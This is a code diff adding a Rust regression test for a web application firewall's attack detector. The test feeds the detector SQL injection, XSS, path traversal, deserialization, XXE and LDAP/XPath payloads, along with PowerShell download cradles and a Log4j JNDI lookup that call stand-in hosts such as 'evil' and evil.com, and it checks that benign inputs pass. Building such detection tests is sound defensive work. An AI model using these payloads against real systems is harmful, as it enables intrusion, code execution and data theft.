@@ -1442,6 +1442,366 @@ fn v2_3_precision_and_recall_regressions() {
 }
 
 #[test]
+fn v2_4_semantic_deepening_and_context_regressions() {
+    use wafi_semantic::context::{Field, FieldContext, Surface};
+
+    // Wave 1: 4-byte overlong UTF-8, U+2044/U+FE12 confusables, PG dollar quotes,
+    // SQL derived-table aliases & nested scalar subqueries, JS constant folding,
+    // Shell variable assignment/slice folding, PowerShell &('i'+'ex') / backtick cradles,
+    // and Python inline eval(compile(...)) / __import__.
+    let engine = Engine::new(Config::default().with_decode());
+    let overlong4 = engine
+        .detect(b"%f0%80%80%ae%f0%80%80%ae%f0%80%80%afetc/passwd")
+        .expect("4-byte overlong UTF-8 path traversal must trigger");
+    assert_eq!(overlong4.language, Language::Path);
+    assert_eq!(overlong4.finding.tier, Tier::High);
+
+    let frac_slash = engine
+        .detect("..⁄..⁄etc⁄passwd".as_bytes())
+        .expect("U+2044 fraction slash path traversal must trigger");
+    assert_eq!(frac_slash.language, Language::Path);
+
+    assert_detects(
+        Language::Sql,
+        &[
+            (
+                "' UNION SELECT $$admin$$, $tag$secret$tag$--",
+                Tier::High,
+                "sql.union_select",
+            ),
+            (
+                "1' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(0x7e,version(),0x7e,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+                Tier::High,
+                "sql.subquery",
+            ),
+        ],
+    );
+
+    assert_detects(
+        Language::Xss,
+        &[
+            (
+                "window[String.fromCharCode(97,108,101,114,116)](1)",
+                Tier::High,
+                "xss.js_breakout",
+            ),
+            ("window[atob('ZXZhbA==')](x)", Tier::High, "xss.js_breakout"),
+            ("window['al'+'e'+'rt'](1)", Tier::High, "xss.js_breakout"),
+        ],
+    );
+
+    assert_detects(
+        Language::Shell,
+        &[
+            (
+                "a=ca;b=t;$a$b /etc/passwd",
+                Tier::High,
+                "shell.command_chain",
+            ),
+            ("x=whoami;${x:0:6}", Tier::High, "shell.command_chain"),
+            ("set a=who&%a:~0,3%ami", Tier::High, "shell.command_chain"),
+            (
+                "&('i'+'ex') (New-Object Net.WebClient).DownloadString('http://evil/a')",
+                Tier::High,
+                "shell.powershell",
+            ),
+            (
+                "i`e`x (i`w`r http://evil/x)",
+                Tier::High,
+                "shell.powershell",
+            ),
+            (
+                "eval(compile('import os;os.system(\"id\")','<string>','exec'))",
+                Tier::High,
+                "shell.code_exec",
+            ),
+            (
+                "__import__('os').popen('id').read()",
+                Tier::High,
+                "shell.code_exec",
+            ),
+        ],
+    );
+
+    // Wave 2: XSS multi-context state machine (CSS hex escapes, entity-decoded srcdoc,
+    // SVG/MathML foreign-namespace <style> mXSS, SVG <animate>, attr breakout to style/href).
+    assert_detects(
+        Language::Xss,
+        &[
+            (
+                r#"<div style="background:url(\6a\61\76\61\73\63\72\69\70\74:alert(1))">"#,
+                Tier::High,
+                "xss.css_expression",
+            ),
+            (
+                r#"<div style="width:\65\78\70\72\65\73\73\69\6f\6e(alert(1))">"#,
+                Tier::High,
+                "xss.css_expression",
+            ),
+            (
+                r#"<iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;"></iframe>"#,
+                Tier::High,
+                "xss.script_tag",
+            ),
+            (
+                r#"<svg><style>&lt;img src=x onerror=alert(1)&gt;</style></svg>"#,
+                Tier::High,
+                "xss.event_handler",
+            ),
+            (
+                r#"<svg><style><![CDATA[<img src=x onerror=alert(1)>]]></style></svg>"#,
+                Tier::High,
+                "xss.event_handler",
+            ),
+            (
+                r#"<svg><animate attributeName="href" values="javascript:alert(1)" /></svg>"#,
+                Tier::High,
+                "xss.svg_animate",
+            ),
+            (
+                r#"" style="background:expression(alert(1))""#,
+                Tier::High,
+                "xss.css_expression",
+            ),
+            (
+                r#"' href='javascript:alert(1)"#,
+                Tier::High,
+                "xss.javascript_uri",
+            ),
+        ],
+    );
+    assert_benign(
+        Language::Xss,
+        &[
+            r#"<style>.btn { color: #333; background: url(/img/a.png); }</style>"#,
+            r#"<svg><animate attributeName="opacity" from="0" to="1" dur="1s" /></svg>"#,
+        ],
+    );
+
+    // Wave 3a: LDAP RFC 4515 filter injection.
+    assert_detects(
+        Language::Lookup,
+        &[
+            ("*)(uid=*))(|(uid=*", Tier::High, "lookup.ldap_filter"),
+            ("admin)(&(password=*))", Tier::High, "lookup.ldap_filter"),
+            ("*)(objectClass=*", Tier::High, "lookup.ldap_filter"),
+            (")(|(cn=*))", Tier::High, "lookup.ldap_filter"),
+            ("(|(uid=admin)(uid=root))", Tier::High, "lookup.ldap_filter"),
+        ],
+    );
+    assert_benign(
+        Language::Lookup,
+        &["(foo) (bar)", "func(a=1)", "(2024)", "hello (world)"],
+    );
+
+    // Wave 3b: Deserialization (Java, PHP, .NET), YAML unsafe tags & alias bombs, Prototype Pollution.
+    assert_detects(
+        Language::NoSql,
+        &[
+            (
+                // Base64(`\xac\xed\x00\x05sr\x00\x0cjava.net.URL\x00\x00`)
+                "rO0ABXNyAAxqYXZhLm5ldC5VUkwAAA==",
+                Tier::High,
+                "deser.java_serialized",
+            ),
+            (
+                // Hex(`\xac\xed\x00\x05sr\x00\x11java.lang.Runtime`)
+                "aced0005737200116a6176612e6c616e672e52756e74696d65",
+                Tier::High,
+                "deser.java_serialized",
+            ),
+            (
+                r#"O:8:"stdClass":1:{s:4:"test";s:4:"data";}"#,
+                Tier::High,
+                "deser.php_object",
+            ),
+            (
+                r#"{"$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework"}"#,
+                Tier::High,
+                "deser.dotnet_type",
+            ),
+            (
+                r#"!!python/object/apply:os.system ["id"]"#,
+                Tier::High,
+                "deser.yaml_tag",
+            ),
+            (
+                "!!javax.script.ScriptEngineManager",
+                Tier::High,
+                "deser.yaml_tag",
+            ),
+            (
+                "a: &a [\"lol\",\"lol\"]\nb: &b [*a,*a,*a,*a]\nc: &c [*b,*b,*b,*b]\nd: &d [*c,*c,*c,*c]",
+                Tier::High,
+                "deser.yaml_alias_bomb",
+            ),
+            (
+                r#"{"__proto__":{"isAdmin":true}}"#,
+                Tier::High,
+                "deser.prototype_pollution",
+            ),
+            (
+                "constructor[prototype][isAdmin]=true",
+                Tier::High,
+                "deser.prototype_pollution",
+            ),
+            (
+                "a.constructor.prototype.polluted=1",
+                Tier::High,
+                "deser.prototype_pollution",
+            ),
+        ],
+    );
+    assert_benign(
+        Language::NoSql,
+        &[
+            "__proto__ documentation article",
+            "name: demo\nversion: 1.0\n",
+            "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9",
+            r#"{"user":"alice","role":"viewer"}"#,
+            // Benign serialized Java app DTO cookie (e.g. eDreams/Opodo FeatureContext).
+            "rO0ABXNyAFNjb20uZWRyZWFtc29kaWdlby5leHBlcmltZW50cy5mZWF0dXJlLmFwaS5jb250ZXh0LkZlYXR1cmVDb250ZXh0JFNlcmlhbGl6YXRpb25Qcm94eQAAAAAAAAABAgADTAACaWR0AERMY29tL2VkcmVh",
+        ],
+    );
+
+    // Wave 3c: Redis literal `\r\n` smuggling + SCAN/DUMP, Path NUL-split & NTFS ADS & .env~,
+    // XML UTF-16 XXE + XPath injection, Template JSP/ASP.NET directives.
+    assert_detects(
+        Language::NoSql,
+        &[
+            (
+                r"foo\r\nCONFIG GET *\r\n",
+                Tier::High,
+                "nosql.redis_command",
+            ),
+            ("SCAN 0 COUNT 1000", Tier::High, "nosql.redis_command"),
+            ("DUMP user:admin", Tier::High, "nosql.redis_command"),
+        ],
+    );
+
+    assert_detects(
+        Language::Path,
+        &[
+            (
+                ".%00./.%00./etc/passwd",
+                Tier::High,
+                "path.traversal_sensitive",
+            ),
+            ("/.env~", Tier::High, "path.sensitive_file"),
+            ("index.php::$DATA", Tier::High, "path.ntfs_ads"),
+            (
+                "web.config:$I30:$INDEX_ALLOCATION",
+                Tier::High,
+                "path.ntfs_ads",
+            ),
+        ],
+    );
+    assert_benign(Language::Path, &["/.env.example", "/.env.template"]);
+
+    // UTF-16LE BOM XXE
+    let mut utf16_xxe = vec![0xFFu8, 0xFE];
+    for &b in br#"<!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>"# {
+        utf16_xxe.push(b);
+        utf16_xxe.push(0);
+    }
+    let utf16_hit = wafi_semantic::xml::detect(&utf16_xxe).expect("UTF-16LE XXE must trigger");
+    assert_eq!(utf16_hit.tier, Tier::High);
+    assert_eq!(utf16_hit.construct, "xml.xxe_external_entity");
+
+    assert_detects(
+        Language::Xml,
+        &[
+            (
+                "' or count(//user)>0 or 'a'='b",
+                Tier::High,
+                "xml.xpath_injection",
+            ),
+            (
+                "'] | //user/password | a['",
+                Tier::High,
+                "xml.xpath_injection",
+            ),
+            (
+                "admin' and string-length(//password)>5 and '1'='1",
+                Tier::High,
+                "xml.xpath_injection",
+            ),
+            ("ancestor::*/password", Tier::High, "xml.xpath_injection"),
+        ],
+    );
+    assert_benign(
+        Language::Xml,
+        &[
+            "https://example.com/a/b",
+            "foo | bar",
+            "std::vector<int>",
+            r#"div[class="pt_product-search-result"][id="wrapper"]:nth-child(3)"#,
+            r#"google_tag_manager["rm"]["13306464"](32)"#,
+        ],
+    );
+
+    assert_detects(
+        Language::Template,
+        &[
+            (
+                r#"<%@ page import="java.lang.Runtime" %>"#,
+                Tier::High,
+                "template.jsp_aspnet_directive",
+            ),
+            (
+                r#"<%@ Register TagPrefix="x" Assembly="System.Web" %>"#,
+                Tier::High,
+                "template.jsp_aspnet_directive",
+            ),
+        ],
+    );
+
+    // Wave 4: Context-aware `detect_field` and cross-field/HPP `detect_request`.
+    let accept_ctx = FieldContext::new(Surface::Header).with_name("Accept");
+    assert!(
+        engine
+            .detect_field(
+                &accept_ctx,
+                b"text/html,application/xhtml+xml;q=0.9,*/*;q=0.8"
+            )
+            .is_none()
+    );
+    let accept_log4j = engine
+        .detect_field(&accept_ctx, b"${jndi:ldap://evil.com/a}")
+        .expect("Log4j in Accept header must still trigger");
+    assert_eq!(accept_log4j.language, Language::Lookup);
+
+    let key_nosql_ctx = FieldContext::new(Surface::QueryValue).with_name("user[$ne]");
+    let key_hit = engine
+        .detect_field(&key_nosql_ctx, b"admin")
+        .expect("bracketed MongoDB operator in query key must trigger via detect_field");
+    assert_eq!(key_hit.language, Language::NoSql);
+
+    let hpp_verdict = engine.detect_request(&[
+        Field::new(Surface::QueryValue, Some("id"), b"1' UNION"),
+        Field::new(Surface::QueryValue, Some("id"), b"SELECT 1,2,3--"),
+    ]);
+    assert_eq!(hpp_verdict.effective_tier, Some(Tier::High));
+    assert!(hpp_verdict.correlated);
+    assert!(hpp_verdict.findings.iter().any(|f| f.from_hpp_assembly));
+
+    let hpp_xss = engine.detect_request(&[
+        Field::new(Surface::QueryValue, Some("q"), b"<img src=x on"),
+        Field::new(Surface::QueryValue, Some("q"), b"error=alert(1)>"),
+    ]);
+    assert_eq!(hpp_xss.effective_tier, Some(Tier::High));
+    assert!(hpp_xss.correlated);
+    assert!(hpp_xss.findings.iter().any(|f| f.from_hpp_assembly));
+
+    let multi_med = engine.detect_request(&[
+        Field::new(Surface::QueryValue, Some("a"), b"{{7*7}}"),
+        Field::new(Surface::QueryValue, Some("b"), b"{{9*9}}"),
+    ]);
+    assert_eq!(multi_med.effective_tier, Some(Tier::High));
+    assert!(multi_med.correlated);
+}
+
+#[test]
 fn all_analysers_handle_arbitrary_bytes_without_panic() {
     let mut state = 0x51a7_cafe_1234_5678u64;
     let mut next = || {
